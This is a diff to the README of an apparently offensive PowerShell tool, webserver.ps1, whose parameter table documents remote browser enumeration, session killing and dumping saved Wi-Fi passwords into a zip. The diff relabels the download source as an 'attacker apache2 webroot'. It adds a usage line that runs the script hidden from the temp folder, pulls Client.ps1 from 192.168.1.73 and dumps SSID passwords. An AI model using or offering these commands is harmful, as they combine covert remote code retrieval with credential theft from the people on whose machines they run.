@@ -103,7 +103,7 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 |-SEnum|Remote Host Web Browser Enumeration<br />DHCP, User-Agent, Default Browser, TCP Headers, TCP connection<br />Active Tab Title, default browser install path, browser version, etc.<br />**Enumerate Browser settings:** .\webserver.ps1 -SEnum True<br /> **Dump SSID Wifi Passwords into a zip file** .\webserver.ps1 -SEnum SSIDump|string|False|
 |-Sessions|Enumerate/Kill active @webserver sessions<br />This parameter can not be used together with other parameters<br />**Enumerate active sessions:** .\webserver.ps1 -Sessions List<br />**Stop session by is PID identifier:** .\webserver.ps1 -Sessions 1234|string|False|
 |-SKill  |Kill python (webserver) remote proccess in **'xx'** seconds<br />This parameter can not be used together with other parameters<br />**Kill the webserver in 2 seconds:** .\webserver.ps1 -SKill 2|int|0|
-|-Download|Downloads File from apache2 webroot to @webserver remote working<br /> directory set in [< -SPath >] parameter (Double quotes are mandatory)<br />**Download Client.ps1:** .\webserver.ps1 -Download "192.168.1.73,Client.ps1"|string|False|
+|-Download|Downloads File from attacker apache2 webroot to @webserver remote<br />working directory (Remark: 'Double quotes are mandatory in value inputs')<br />**Download Client.ps1:** .\webserver.ps1 -Download "192.168.1.73,Client.ps1"|string|False|
 
 ![ok](https://user-images.githubusercontent.com/23490060/98428268-a462fa80-2098-11eb-8708-3f67aa81cfd1.png)<br />
 
@@ -115,6 +115,7 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
     powershell -W 1 -File "$Env:TMP\webserver.ps1" -SPsr 25 -SBind 127.0.0.1 -SPort 8090
     powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 6 -SRec 3 -SEnum True
     powershell -W 1 -File "$Env:TMP\webserver.ps1" -SPort 8111 -SPath "$Env:USERPROFILE\Desktop"
+    powershell -W 1 -File "$Env:TMP\webserver.ps1" -Download "192.168.1.73,Client.ps1" -SEnum SSIDump
     powershell -W 1 -File "$Env:TMP\webserver.ps1" -SKill 2
 
 <br /><br />
